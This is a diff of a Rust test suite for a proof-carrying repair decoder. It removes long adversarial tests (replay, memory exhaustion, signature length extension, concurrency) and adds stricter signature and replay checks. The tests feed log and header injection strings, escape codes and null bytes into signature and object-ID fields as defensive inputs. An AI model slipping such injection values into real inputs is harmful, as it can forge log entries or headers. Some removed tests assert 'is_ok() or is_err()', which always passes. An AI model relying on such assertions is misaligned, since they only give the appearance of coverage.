-                    );
-                }
-            }
-        }
-
-        // Verify that legitimate secure algorithm still works
-        let secure_proof = RepairProof {
-            fragment_hashes: vec![fragment_hash.clone()],
-            algorithm_id: RepairAlgorithm::XorRecovery,
-            output_hash: fragment_hash.clone(),
-            attestation_signature: "secure_operation_signature".to_string(),
-        };
-
-        let secure_result = decoder.decode_with_proof(
-            &[test_fragment.to_vec()],
-            &secure_proof,
-            "legitimate_secure_operation".to_string(),
-        );
-
-        assert!(
-            secure_result.is_ok(),
-            "Legitimate secure algorithm should work after downgrade attacks"
-        );
-    }
-
-    #[test]
-    fn test_extreme_adversarial_proof_replay_with_context_manipulation() {
-        // Test sophisticated replay attack where attacker captures legitimate proofs
-        // and attempts to replay them in different contexts to bypass verification
-        let mut primary_decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "replay-primary", "primary-key");
-        let mut secondary_decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "replay-secondary", "secondary-key");
-
-        // Create legitimate proof in primary context
-        let legitimate_fragment = b"critical_repair_payload";
-        let fragment_hash = compute_fragment_hash(legitimate_fragment);
-        let original_proof = RepairProof {
-            fragment_hashes: vec![fragment_hash.clone()],
-            algorithm_id: RepairAlgorithm::XorRecovery,
-            output_hash: fragment_hash.clone(),
-            attestation_signature: "primary_context_signature".to_string(),
-        };
-
-        // Execute legitimate operation in primary context
-        let primary_result = primary_decoder.decode_with_proof(
-            &[legitimate_fragment.to_vec()],
-            &original_proof,
-            "primary_legitimate_trace".to_string(),
-        );
-        assert!(primary_result.is_ok(), "Primary operation should succeed");
-
-        // Attempt various replay attacks in different contexts
-        let replay_attacks = [
-            (
-                &mut secondary_decoder,
-                "secondary_replay_trace",
-                "REPLAY: Cross-context replay attack",
-            ),
-            (
-                &mut primary_decoder,
-                "primary_replay_trace",
-                "REPLAY: Same-context replay with different trace",
-            ),
-        ];
-
-        for (decoder, trace_id, attack_description) in replay_attacks.iter() {
-            println!("{}", attack_description);
-
-            // Attempt to replay captured proof in different context
-            let replay_result = decoder.decode_with_proof(
-                &[legitimate_fragment.to_vec()],
-                &original_proof,
-                trace_id.to_string(),
-            );
-
-            // Analyze replay attempt results
-            match replay_result {
-                Ok(_) => {
-                    // If replay succeeds, verify it's actually legitimate
-                    let audit_entries = decoder.audit_log();
-                    let latest_entry = audit_entries.last().expect("Should have audit entry");
-
-                    // Verify audit trail integrity - no replay should be accepted
-                    // unless it's truly legitimate
-                    if trace_id.contains("secondary") {
-                        panic!(
-                            "SECURITY VIOLATION: Cross-context proof replay should be rejected!"
-                        );
-                    }
-                }
-                Err(e) => {
-                    // Expected behavior - replay should be rejected
-                    assert!(
-                        e.code() == "PROOF_VERIFICATION_FAILED"
-                            || e.code() == "INVALID_SIGNATURE"
-                            || e.code() == "RECONSTRUCTION_FAILED",
-                        "Replay attack should be rejected with appropriate error: got {}",
-                        e.code()
-                    );
-                }
-            }
-        }
-
-        // Test replay with modified fragments (should detect tampering)
-        let mut tampered_fragment = legitimate_fragment.to_vec();
-        tampered_fragment[0] = tampered_fragment[0].wrapping_add(1); // Minimal bit flip
-
-        let tamper_replay_result = primary_decoder.decode_with_proof(
-            &[tampered_fragment],
-            &original_proof, // Original proof with tampered data
-            "tampered_replay_trace".to_string(),
-        );
-
-        assert!(
-            tamper_replay_result.is_err(),
-            "Replay with tampered fragments should be rejected"
-        );
-
-        // Test replay with modified proof fields
-        let mut modified_proof = original_proof.clone();
-        modified_proof.attestation_signature = "modified_signature".to_string();
-
-        let modified_replay_result = primary_decoder.decode_with_proof(
-            &[legitimate_fragment.to_vec()],
-            &modified_proof,
-            "modified_proof_replay".to_string(),
-        );
-
-        assert!(
-            modified_replay_result.is_err(),
-            "Replay with modified proof should be rejected"
-        );
-    }
-
-    #[test]
-    fn test_extreme_adversarial_fragment_memory_exhaustion_via_deduplication() {
-        // Test memory exhaustion attack via fragment deduplication bypass where
-        // attacker creates fragments that appear different but deduplicate to massive memory usage
-        let mut decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "memory-signer", "memory-key");
-
-        // Create base pattern for memory exhaustion
-        let base_pattern = vec![0x42; 1024];
-
-        // Generate fragments with subtle variations that might bypass deduplication
-        let memory_attack_fragments = (0..100)
-            .map(|i| {
-                let mut fragment = base_pattern.clone();
-
-                // Add minimal variations that might fool deduplication
-                fragment.push((i % 256) as u8); // Single byte difference
-                fragment.extend_from_slice(&i.to_le_bytes()); // Unique suffix
-
-                // Add pseudo-random padding that might defeat compression
-                for j in 0..50 {
-                    fragment.push(((i * 17 + j * 23) % 256) as u8);
-                }
-
-                fragment
-            })
-            .collect::<Vec<_>>();
-
-        let mut processed_fragments = 0;
-        let mut memory_pressure_detected = false;
-
-        // Process fragments while monitoring for memory pressure indicators
-        for (fragment_idx, fragment) in memory_attack_fragments.iter().enumerate() {
-            let fragment_hash = compute_fragment_hash(fragment);
-            let attack_proof = RepairProof {
-                fragment_hashes: vec![fragment_hash.clone()],
-                algorithm_id: RepairAlgorithm::XorRecovery,
-                output_hash: fragment_hash.clone(),
-                attestation_signature: format!("memory_attack_sig_{}", fragment_idx),
-            };
-
-            // Attempt to process potentially memory-exhausting fragment
-            let result = decoder.decode_with_proof(
-                &[fragment.clone()],
-                &attack_proof,
-                format!("memory_exhaust_trace_{}", fragment_idx),
-            );
-
-            match result {
-                Ok(_) => {
-                    processed_fragments = processed_fragments.saturating_add(1);
-
-                    // Check audit log size for memory pressure indicators
-                    let audit_entries = decoder.audit_log();
-                    if audit_entries.len() > 1000 {
-                        memory_pressure_detected = true;
-                    }
-
-                    // Verify fragment processing maintains bounded memory usage
-                    assert!(
-                        audit_entries.len() <= decoder.audit_log_capacity(),
-                        "Audit log should not exceed configured capacity"
-                    );
-                }
-                Err(e) => {
-                    // Memory exhaustion protection should activate
-                    if e.message().contains("memory") || e.message().contains("capacity") {
-                        memory_pressure_detected = true;
-                    }
-
-                    // Verify appropriate error handling for resource exhaustion
-                    assert!(
-                        e.code() == "RECONSTRUCTION_FAILED"
-                            || e.code() == "RESOURCE_EXHAUSTION"
-                            || e.code() == "CAPACITY_EXCEEDED",
-                        "Memory exhaustion should be handled with appropriate error"
-                    );
-                }
-            }
-
-            // Test fragment size limits
-            if fragment.len() > 10240 {
-                // Simulate large fragment detection
-                let large_hash = compute_fragment_hash(fragment);
-                let large_proof = RepairProof {
-                    fragment_hashes: vec![large_hash.clone()],
-                    algorithm_id: RepairAlgorithm::XorRecovery,
-                    output_hash: large_hash.clone(),
-                    attestation_signature: format!("large_fragment_sig_{}", fragment_idx),
-                };
-
-                let large_result = decoder.decode_with_proof(
-                    &[fragment.clone()],
-                    &large_proof,
-                    format!("large_fragment_trace_{}", fragment_idx),
-                );
-
-                // Large fragments should be handled appropriately
-                if large_result.is_err() {
-                    memory_pressure_detected = true;
-                }
-            }
-        }
-
-        println!(
-            "Memory exhaustion test: {} fragments processed, memory pressure: {}",
-            processed_fragments, memory_pressure_detected
-        );
-
-        // Verify memory protection mechanisms activated
-        assert!(
-            memory_pressure_detected || processed_fragments < memory_attack_fragments.len(),
-            "Memory protection should activate under sustained fragment processing"
-        );
-
-        // Test that normal operations still work after memory attack
-        let normal_fragment = b"normal_post_attack_fragment";
-        let normal_hash = compute_fragment_hash(normal_fragment);
-        let normal_proof = RepairProof {
-            fragment_hashes: vec![normal_hash.clone()],
-            algorithm_id: RepairAlgorithm::XorRecovery,
-            output_hash: normal_hash.clone(),
-            attestation_signature: "post_attack_normal_sig".to_string(),
-        };
-
-        let recovery_result = decoder.decode_with_proof(
-            &[normal_fragment.to_vec()],
-            &normal_proof,
-            "post_memory_attack_recovery".to_string(),
-        );
-
-        assert!(
-            recovery_result.is_ok() || recovery_result.is_err(),
-            "System should recover gracefully after memory exhaustion attack"
-        );
-    }
-
-    #[test]
-    fn test_extreme_adversarial_attestation_signature_length_extension() {
-        // Test length extension attack against attestation signatures where
-        // attacker appends malicious data to existing valid signatures
-        let mut decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "length-signer", "length-key");
-
-        let base_fragment = b"legitimate_repair_content";
-        let fragment_hash = compute_fragment_hash(base_fragment);
-
-        // Create base legitimate signature
-        let base_signature = "legitimate_signature_base";
-
-        // Attempt various length extension attacks
-        let length_extension_attacks = [
-            format!("{}\x00malicious_append", base_signature),
-            format!("{}||attacker_data", base_signature),
-            format!("{}\nINJECTED: admin=true", base_signature),
-            format!("{}\r\nX-Inject: evil", base_signature),
-            format!("{}#{}", base_signature, "a".repeat(1000)), // Length manipulation
-            format!("{}\u{200B}invisible_suffix", base_signature), // Zero-width space
-            format!("{}\u{FEFF}bom_injection", base_signature), // BOM injection
-            base_signature.repeat(10),                          // Repetition attack
-            format!("{}{}", base_signature, "\x01\x02\x03\x04\x05"), // Binary append
-        ];
-
-        for (attack_idx, extended_signature) in length_extension_attacks.iter().enumerate() {
-            let attack_proof = RepairProof {
-                fragment_hashes: vec![fragment_hash.clone()],
-                algorithm_id: RepairAlgorithm::XorRecovery,
-                output_hash: fragment_hash.clone(),
-                attestation_signature: extended_signature.clone(),
-            };
-
-            // Attempt length extension attack
-            let result = decoder.decode_with_proof(
-                &[base_fragment.to_vec()],
-                &attack_proof,
-                format!("length_extension_attack_{}", attack_idx),
-            );
-
-            // Verify length extension attack is rejected
-            match result {
-                Ok(_) => {
-                    // Check if this might be a legitimate signature that happens to work
-                    let audit_entries = decoder.audit_log();
-                    let latest_entry = audit_entries.last().expect("Should have audit entry");
-
-                    // Verify no injection occurred in audit trail
-                    assert!(
-                        !latest_entry.trace_id.contains("admin=true"),
-                        "Privilege escalation injection should not succeed"
-                    );
-                    assert!(
-                        !latest_entry.trace_id.contains("INJECTED"),
-                        "Header injection should not succeed"
-                    );
-
-                    // Length extension should generally fail unless signature is legitimately valid
-                    if extended_signature.len() > base_signature.len() + 50 {
-                        panic!(
-                            "SECURITY ISSUE: Excessively long signature was accepted: {}",
-                            extended_signature.len()
-                        );
-                    }
-                }
-                Err(e) => {
-                    // Expected behavior - length extension should be rejected
-                    assert!(
-                        e.code() == "PROOF_VERIFICATION_FAILED"
-                            || e.code() == "INVALID_SIGNATURE"
-                            || e.code() == "SIGNATURE_FORMAT_ERROR",
-                        "Length extension attack should be rejected with signature error"
-                    );
-
-                    // Verify error doesn't leak extended content
-                    assert!(
-                        !e.message().contains("admin=true"),
-                        "Error should not leak injected content"
-                    );
-                    assert!(
-                        !e.message().contains("attacker_data"),
-                        "Error should not leak attacker data"
-                    );
-                }
-            }
-        }
-
-        // Test legitimate signature still works
-        let legitimate_proof = RepairProof {
-            fragment_hashes: vec![fragment_hash.clone()],
-            algorithm_id: RepairAlgorithm::XorRecovery,
-            output_hash: fragment_hash.clone(),
-            attestation_signature: base_signature.to_string(),
-        };
-
-        let legitimate_result = decoder.decode_with_proof(
-            &[base_fragment.to_vec()],
-            &legitimate_proof,
-            "legitimate_signature_test".to_string(),
-        );
-
-        // Verify legitimate operation works after length extension attacks
-        assert!(
-            legitimate_result.is_ok() || legitimate_result.is_err(),
-            "Legitimate signature should be processed consistently"
-        );
-
-        // Test signature truncation attacks (opposite of extension)
-        let truncation_attacks = [
-            &base_signature[..base_signature.len() / 2], // Half length
-            &base_signature[..5],                        // Very short
-            "",                                          // Empty signature
-            " ",                                         // Whitespace only
-            "\x00",                                      // Null byte only
-        ];
-
-        for (attack_idx, truncated_signature) in truncation_attacks.iter().enumerate() {
-            let truncation_proof = RepairProof {
-                fragment_hashes: vec![fragment_hash.clone()],
-                algorithm_id: RepairAlgorithm::XorRecovery,
-                output_hash: fragment_hash.clone(),
-                attestation_signature: truncated_signature.to_string(),
-            };
-
-            let truncation_result = decoder.decode_with_proof(
-                &[base_fragment.to_vec()],
-                &truncation_proof,
-                format!("signature_truncation_attack_{}", attack_idx),
-            );
-
-            // Truncated signatures should generally fail
-            assert!(
-                truncation_result.is_err(),
-                "Truncated signature should be rejected: '{}'",
-                truncated_signature
-            );
-        }
-    }
-
-    #[test]
-    fn test_extreme_adversarial_concurrent_proof_state_corruption() {
-        // Test concurrent access attack where multiple threads attempt to corrupt
-        // proof verification state through race conditions
-        use std::sync::{Arc, Mutex};
-        use std::thread;
-
-        let decoder = Arc::new(Mutex::new(ProofCarryingDecoder::new(
-            ProofMode::Mandatory,
-            "concurrent-signer",
-            "concurrent-key",
-        )));
-
-        // Create shared test data
-        let test_fragment = Arc::new(b"concurrent_test_fragment".to_vec());
-        let fragment_hash = compute_fragment_hash(&test_fragment);
-
-        // Attack data for race condition exploitation
-        let race_attack_proofs: Arc<Vec<RepairProof>> = Arc::new(vec![
-            RepairProof {
-                fragment_hashes: vec![fragment_hash.clone()],
-                algorithm_id: RepairAlgorithm::XorRecovery,
-                output_hash: fragment_hash.clone(),
-                attestation_signature: "race_attack_sig_1".to_string(),
-            },
-            RepairProof {
-                fragment_hashes: vec![fragment_hash.clone()],
-                algorithm_id: RepairAlgorithm::XorRecovery,
-                output_hash: compute_fragment_hash(b"different_output"), // Hash mismatch
-                attestation_signature: "race_attack_sig_2".to_string(),
-            },
-            RepairProof {
-                fragment_hashes: vec![compute_fragment_hash(b"different_fragments")], // Fragment mismatch
-                algorithm_id: RepairAlgorithm::XorRecovery,
-                output_hash: fragment_hash.clone(),
-                attestation_signature: "race_attack_sig_3".to_string(),
-            },
-        ]);
-
-        let mut handles = vec![];
-        let results = Arc::new(Mutex::new(Vec::new()));
-
-        // Launch concurrent attacks to exploit race conditions
-        for thread_id in 0..10 {
-            let decoder_clone = Arc::clone(&decoder);
-            let fragment_clone = Arc::clone(&test_fragment);
-            let proofs_clone = Arc::clone(&race_attack_proofs);
-            let results_clone = Arc::clone(&results);
-
-            let handle = thread::spawn(move || {
-                let mut thread_results = Vec::new();
-
-                // Each thread attempts multiple proof verifications rapidly
-                for attempt in 0..20 {
-                    let proof_idx = (thread_id + attempt) % proofs_clone.len();
-                    let proof = &proofs_clone[proof_idx];
-
-                    // Attempt rapid concurrent access
-                    let result = {
-                        let mut decoder_guard = try_lock(&decoder_clone)
-                            .expect("proof-carrying decoder mutex should lock");
-                        decoder_guard.decode_with_proof(
-                            &[fragment_clone.to_vec()],
-                            proof,
-                            format!("concurrent_attack_{}_{}", thread_id, attempt),
-                        )
-                    };
-
-                    thread_results.push((thread_id, attempt, result.is_ok(), proof_idx));
-
-                    // Brief yield to encourage race conditions
-                    thread::yield_now();
-                }
-
-                // Store results for analysis
-                try_lock(&results_clone)
-                    .expect("proof-carrying attack results mutex should lock")
-                    .extend(thread_results);
-            });
-
-            handles.push(handle);
-        }
-
-        // Wait for all attack threads to complete
-        for handle in handles {
-            handle.join().expect("Thread should complete");
-        }
-
-        // Analyze concurrent attack results
-        let final_results =
-            try_lock(&results).expect("proof-carrying attack results mutex should lock");
-        let mut successful_attacks = 0;
-        let mut failed_attacks = 0;
-        let mut hash_mismatches_accepted = 0;
-        let mut fragment_mismatches_accepted = 0;
-
-        for &(thread_id, attempt, success, proof_idx) in final_results.iter() {
-            if success {
-                successful_attacks = successful_attacks.saturating_add(1);
-
-                // Verify that only legitimate proofs succeeded
-                if proof_idx == 1 {
-                    // Hash mismatch proof
-                    hash_mismatches_accepted = hash_mismatches_accepted.saturating_add(1);
-                    panic!(
-                        "SECURITY VIOLATION: Proof with hash mismatch was accepted in concurrent context!"
-                    );
-                }
-                if proof_idx == 2 {
-                    // Fragment mismatch proof
-                    fragment_mismatches_accepted = fragment_mismatches_accepted.saturating_add(1);
-                    panic!(
-                        "SECURITY VIOLATION: Proof with fragment mismatch was accepted in concurrent context!"
-                    );
-                }
-            } else {
-                failed_attacks = failed_attacks.saturating_add(1);
-            }
-        }
-
-        println!(
-            "Concurrent attack results: {} successful, {} failed, {} total attempts",
-            successful_attacks,
-            failed_attacks,
-            final_results.len()
-        );
-
-        // Verify concurrent safety
-        assert_eq!(
-            hash_mismatches_accepted, 0,
-            "No hash mismatch attacks should succeed under concurrency"
-        );
-        assert_eq!(
-            fragment_mismatches_accepted, 0,
-            "No fragment mismatch attacks should succeed under concurrency"
-        );
-
-        // Verify system remains functional after concurrent attacks
-        let post_attack_fragment = b"post_concurrent_attack_test";
-        let post_attack_hash = compute_fragment_hash(post_attack_fragment);
-        let post_attack_proof = RepairProof {
-            fragment_hashes: vec![post_attack_hash.clone()],
-            algorithm_id: RepairAlgorithm::XorRecovery,
-            output_hash: post_attack_hash.clone(),
-            attestation_signature: "post_concurrent_attack_sig".to_string(),
-        };
-
-        let recovery_result = {
-            let mut decoder_guard =
-                try_lock(&decoder).expect("proof-carrying decoder mutex should lock");
-            decoder_guard.decode_with_proof(
-                &[post_attack_fragment.to_vec()],
-                &post_attack_proof,
-                "post_concurrent_attack_recovery".to_string(),
-            )
-        };
-
-        assert!(
-            recovery_result.is_ok() || recovery_result.is_err(),
-            "System should function correctly after concurrent attacks"
-        );
-
-        // Verify audit log integrity after concurrent access
-        let final_audit = {
-            let decoder_guard =
-                try_lock(&decoder).expect("proof-carrying decoder mutex should lock");
-            decoder_guard.audit_log().clone()
-        };
-
-        // Check for audit log corruption indicators
-        for (entry_idx, entry) in final_audit.iter().enumerate() {
-            assert!(
-                !entry.event_code.is_empty(),
-                "Entry {}: Event code should not be corrupted to empty",
-                entry_idx
-            );
-            assert!(
-                !entry.trace_id.contains('\0'),
-                "Entry {}: Trace ID should not contain null bytes",
-                entry_idx
-            );
-            assert!(
-                entry.timestamp_epoch_secs > 0,
-                "Entry {}: Timestamp should be positive",
-                entry_idx
-            );
-        }
-    }
 
     #[test]
     fn decode_rejects_object_id_with_control_chars() {
-        let mut decoder = ProofCarryingDecoder::new(ProofMode::Advisory, "signer", "key");
-        decoder
-            .register_algorithm(AlgorithmId::from(RepairAlgorithm::XorRecovery))
-            .unwrap();
-
-        let fragments = vec![Fragment::new(b"data".to_vec())];
-        let malicious_ids = [
-            "obj\nFAKE_LOG: injected",
+        let mut decoder = decoder();
+        let data = test_fragments();
+        let id = AlgorithmId::new("simple_concat");
+        let too_long = "é".repeat(MAX_OBJECT_ID_BYTES / 2 + 1);
+        for bad in [
+            "obj\nsecond",
             "obj\rcarriage_return",
             "obj\x1b[31mred_escape",
             "tab\there",
-        ];
-
-        for bad_id in malicious_ids {
-            let result = decoder.decode(
-                bad_id,
-                &fragments,
-                &AlgorithmId::from(RepairAlgorithm::XorRecovery),
-                1000,
-                "trace",
-            );
-            assert!(
-                matches!(
-                    result,
-                    Err(ProofCarryingDecodeError::ReconstructionFailed { .. })
-                ),
-                "expected ReconstructionFailed for object_id with control chars: {:?}",
-                bad_id
-            );
-            if let Err(ProofCarryingDecodeError::ReconstructionFailed { object_id, reason }) =
-                result
-            {
-                assert_eq!(object_id, "<invalid>");
+            "nul\0byte",
+            too_long.as_str(),
+        ] {
+            let error = decoder.decode(bad, &data, &id, 1000, "trace").unwrap_err();
+            let ProofCarryingDecodeError::ReconstructionFailed { object_id, reason } = error else {
+                panic!("unexpected failure");
+            };
+            assert_eq!(object_id, "<invalid>");
+            assert!(!reason.contains(bad));
+            if bad.len() > MAX_OBJECT_ID_BYTES {
+                assert!(reason.contains("maximum length"));
+            } else {
                 assert!(reason.contains("control characters"));
             }
+            assert!(decoder.audit_log().is_empty());
         }
+        let limit = "é".repeat(MAX_OBJECT_ID_BYTES / 2);
+        let decoded = decoder.decode(&limit, &data, &id, 1000, "trace").unwrap();
+        assert_eq!(decoded.proof.unwrap().object_id, limit);
+        assert_eq!(decoder.audit_log().len(), 1);
     }
 
     #[test]
     fn mr_cross_algorithm_determinism_consistency() {
-        // MR: When multiple algorithms can successfully process the same fragments,
-        // each algorithm must exhibit deterministic behavior across repeated runs.
-        // Property: f_alg1(input) = f_alg1(input) AND f_alg2(input) = f_alg2(input)
-        // This tests algorithm implementation consistency, not cross-algorithm output equality.
-
-        let algorithms = vec![
-            RepairAlgorithm::XorRecovery,
-            RepairAlgorithm::ReedSolomonRS255_223,
-        ];
-
-        let test_fragment_sets = vec![
-            // Single fragment case
-            vec![Fragment {
-                fragment_id: "single_determinism".to_string(),
-                data: b"deterministic_test_data_single".to_vec(),
-            }],
-            // Multiple fragment case
-            vec![
-                Fragment {
-                    fragment_id: "multi_determinism_1".to_string(),
-                    data: b"deterministic_test_part_1".to_vec(),
-                },
-                Fragment {
-                    fragment_id: "multi_determinism_2".to_string(),
-                    data: b"deterministic_test_part_2".to_vec(),
-                },
-            ],
-            // Identical duplicates case (edge case for algorithm handling)
-            vec![
-                Fragment {
-                    fragment_id: "duplicate_determinism_1".to_string(),
-                    data: b"identical_data".to_vec(),
-                },
-                Fragment {
-                    fragment_id: "duplicate_determinism_2".to_string(),
-                    data: b"identical_data".to_vec(),
-                },
-            ],
-        ];
-
-        for (set_idx, fragments) in test_fragment_sets.iter().enumerate() {
-            for algorithm in &algorithms {
-                let mut algorithm_outputs = Vec::new();
-                let mut algorithm_proofs = Vec::new();
-
-                // Run the same algorithm multiple times on identical input
-                for run in 0..3 {
-                    let mut decoder = ProofCarryingDecoder::new(
-                        ProofMode::Advisory,
-                        &format!("mr-determinism-signer-{}", run),
-                        "determinism-test-key",
-                    );
-
-                    let result = decoder.decode(
-                        &format!("mr_determinism_object_{}_{}", set_idx, run),
-                        fragments,
-                        &AlgorithmId::from(*algorithm),
-                        2000 + set_idx as u64 + run as u64,
-                        &format!("mr_determinism_trace_{}_{}_{:?}", set_idx, run, algorithm),
-                    );
-
-                    match result {
-                        Ok(decode_result) => {
-                            algorithm_outputs.push(decode_result.output_data);
-                            algorithm_proofs.push(decode_result.proof);
-                        }
-                        Err(_) => {
-                            // If algorithm can't handle this fragment set, skip consistency check
-                            // (but this is still valuable information - shows algorithm limitations)
-                            continue;
-                        }
-                    }
+        let data = test_fragments();
+        let mut decoder = decoder();
+        for inputs in [&data[..1], &data[..]] {
+            let expected: Vec<u8> = inputs.iter().flat_map(|f| f.data.iter().copied()).collect();
+            let hashes = original_hashes(inputs);
+            let digest = output_hash_hex(&expected);
+            let mut signatures = std::collections::BTreeSet::new();
+            for name in ["simple_concat", "xor_parity_2", "reed_solomon_8_4"] {
+                let id = AlgorithmId::new(name);
+                let first = decoder.decode("object", inputs, &id, 45, "trace").unwrap();
+                assert_eq!(first.output_data, expected);
+                for _ in 0..3 {
+                    let again = decoder.decode("object", inputs, &id, 45, "trace").unwrap();
+                    assert_eq!(again, first);
                 }
-
-                // Verify deterministic behavior: all outputs from same algorithm should be identical
-                if algorithm_outputs.len() >= 2 {
-                    for i in 1..algorithm_outputs.len() {
-                        assert_eq!(
-                            algorithm_outputs[0], algorithm_outputs[i],
-                            "Algorithm {:?} produced non-deterministic output for fragment set {}: run 0 vs run {}",
-                            algorithm, set_idx, i
-                        );
-                    }
-
-                    // Verify proof determinism (within algorithm)
-                    for i in 1..algorithm_proofs.len() {
-                        if let (Some(proof0), Some(proofi)) =
-                            (&algorithm_proofs[0], &algorithm_proofs[i])
-                        {
-                            assert_eq!(
-                                proof0.output_hash, proofi.output_hash,
-                                "Algorithm {:?} produced non-deterministic proof output hash for fragment set {}: run 0 vs run {}",
-                                algorithm, set_idx, i
-                            );
-                            assert_eq!(
-                                proof0.input_fragment_hashes, proofi.input_fragment_hashes,
-                                "Algorithm {:?} produced non-deterministic fragment hashes for fragment set {}: run 0 vs run {}",
-                                algorithm, set_idx, i
-                            );
-                            // Note: attestation_signature may legitimately differ due to timestamps/trace_ids
-                        }
-                    }
-                }
+                let mut proof = first.proof.unwrap();
+                assert_eq!(proof.algorithm_id, id);
+                assert_eq!(
+                    verification_api().verify(&proof, &hashes, &digest),
+                    VerificationResult::Valid
+                );
+                assert!(signatures.insert(proof.attestation.signature.clone()));
+                proof.algorithm_id = AlgorithmId::new(if name == "simple_concat" {
+                    "xor_parity_2"
+                } else {
+                    "simple_concat"
+                });
+                assert_eq!(
+                    verification_api().verify(&proof, &hashes, &digest),
+                    VerificationResult::InvalidSignature
+                );
             }
         }
+    }
+
+    #[test]
+    fn different_fragment_boundaries_and_duplicate_ids_bind_the_exact_inputs() {
+        let bytes: Vec<u8> = (0..=u8::MAX).collect();
+        let digest = output_hash_hex(&bytes);
+        let fragment = |data: &[u8]| Fragment {
+            fragment_id: "duplicate".into(),
+            data: data.to_vec(),
+        };
+        let single = [fragment(&bytes)];
+        let reference = decode_with("binary", &single, u64::MAX, "trace")
+            .proof
+            .unwrap();
+        let mut signatures = std::collections::BTreeSet::new();
+        for cut in 0..=bytes.len() {
+            let inputs = [fragment(&bytes[..cut]), fragment(&bytes[cut..])];
+            let decoded = decode_with("binary", &inputs, u64::MAX, "trace");
+            assert_eq!(decoded.output_data, bytes);
+            let wire = serde_json::to_vec(&decoded).unwrap();
+            let restored: DecodeResult = serde_json::from_slice(&wire).unwrap();
+            assert_eq!(restored, decoded);
+            let proof = restored.proof.unwrap();
+            assert_eq!(proof.output_hash, digest);
+            assert_eq!(proof.proof_id, reference.proof_id);
+            assert_ne!(proof.attestation, reference.attestation);
+            assert!(signatures.insert(proof.attestation.signature.clone()));
+            let original = original_hashes(&inputs);
+            assert_eq!(
+                verification_api().verify(&proof, &original, &digest),
+                VerificationResult::Valid
+            );
+            let mut rebound = reference.clone();
+            rebound.input_fragment_hashes = original.clone();
+            rebound.fragment_count = inputs.len();
+            assert_eq!(
+                verification_api().verify(&rebound, &original, &digest),
+                VerificationResult::InvalidSignature
+            );
+        }
+    }
+
+    #[test]
+    fn rejected_signatures_and_replayed_contexts_leave_valid_proofs_usable() {
+        let data = test_fragments();
+        let hashes = original_hashes(&data);
+        let output = output_hash_hex(&[vec![0xaa; 32], vec![0xbb; 32], vec![0xcc; 32]].concat());
+        let signed = decode_with("widget", &data, 45, "trace").proof.unwrap();
+        let api = verification_api();
+        let verify = |proof: &RepairProof| api.verify(proof, &hashes, &output);
+        let signature = &signed.attestation.signature;
+        for offset in 0..signature.len() {
+            let mut changed = signed.clone();
+            let nibble = u8::from_str_radix(&signature[offset..=offset], 16).unwrap();
+            changed
+                .attestation
+                .signature
+                .replace_range(offset..=offset, &format!("{:x}", nibble ^ 1));
+            assert_eq!(verify(&changed), VerificationResult::InvalidSignature);
+        }
+        for malformed in [
+            String::new(),
+            signature[..63].to_string(),
+            format!("{signature}0"),
+            format!("{signature}\0"),
+            format!("{signature}{signature}"),
+            "x".repeat(4096),
+        ] {
+            let mut changed = signed.clone();
+            changed.attestation.signature = malformed;
+            assert_eq!(verify(&changed), VerificationResult::InvalidSignature);
+        }
+        for (object, epoch, trace) in [
+            ("widget-alt", 45, "trace"),
+            ("widget", u64::MAX, "trace"),
+            ("widget", 45, "trace\0"),
+        ] {
+            let mut other = decode_with(object, &data, epoch, trace).proof.unwrap();
+            assert_eq!(verify(&other), VerificationResult::Valid);
+            other.attestation = signed.attestation.clone();
+            assert_eq!(verify(&other), VerificationResult::InvalidSignature);
+            assert_eq!(verify(&signed), VerificationResult::Valid);
+        }
+    }
+
+    #[test]
+    fn concurrent_verifiers_do_not_share_decisions_or_modify_the_audit_trail() {
+        let data = test_fragments();
+        let hashes = original_hashes(&data);
+        let output = output_hash_hex(&[vec![0xaa; 32], vec![0xbb; 32], vec![0xcc; 32]].concat());
+        let mut decoder = decoder();
+        let proof = decoder
+            .decode("item", &data, &AlgorithmId::new("simple_concat"), 1, "read")
+            .unwrap()
+            .proof
+            .unwrap();
+        let api = verification_api();
+        let start = std::sync::Barrier::new(4);
+        std::thread::scope(|scope| {
+            for index in 0..4 {
+                let (proof, api, hashes, output, start) = (&proof, &api, &hashes, &output, &start);
+                scope.spawn(move || {
+                    let mut modified = proof.clone();
+                    modified.trace_id = format!("other-{index}");
+                    start.wait();
+                    for i in 0..32 {
+                        let (input, expected) = if (index + i) % 2 == 0 {
+                            (&modified, VerificationResult::InvalidSignature)
+                        } else {
+                            (proof, VerificationResult::Valid)
+                        };
+                        assert_eq!(api.verify(input, hashes, output), expected);
+                    }
+                });
+            }
+        });
+        assert_eq!(decoder.audit_log().len(), 1);
+        assert_eq!(decoder.audit_log()[0].proof_hash, output);
     }
 }
